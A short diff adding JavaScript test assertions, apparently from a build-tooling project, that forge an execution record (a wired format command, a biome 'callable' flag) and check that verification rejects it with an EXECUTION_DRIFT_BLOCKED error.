+  execute(ws, basePlanFile, basePlan, { baseline: baseFile, executionOut: realExecOut, env: stubs.env });
+  const forged = readJson(realExecOut);
+  forged.resolvedSlots.format = { state: 'wired', command: 'pnpm run format', provenance: 'wired:preset:recommended' };
+  const forgedFile = path.join(ws.out, 'forged-exec.json');
+  fs.writeFileSync(forgedFile, JSON.stringify(forged, null, 2));
+  const badVer = verify(ws, basePlanFile, { baseline: baseFile, execution: forgedFile, expect: EXIT.ERROR });
+  assert.equal(badVer.report, null);
+  assert.match(badVer.result.stderr, /EXECUTION_DRIFT_BLOCKED/);
+
+  const forgedCallable = readJson(realExecOut);
+  forgedCallable.provision.callable.biome.ok = true;
+  const forgedCallableFile = path.join(ws.out, 'forged-callable.json');
+  fs.writeFileSync(forgedCallableFile, JSON.stringify(forgedCallable, null, 2));
+  const badVer2 = verify(ws, basePlanFile, { baseline: baseFile, execution: forgedCallableFile, expect: EXIT.ERROR });
+  assert.equal(badVer2.report, null);
+  assert.match(badVer2.result.stderr, /EXECUTION_DRIFT_BLOCKED/);
 });
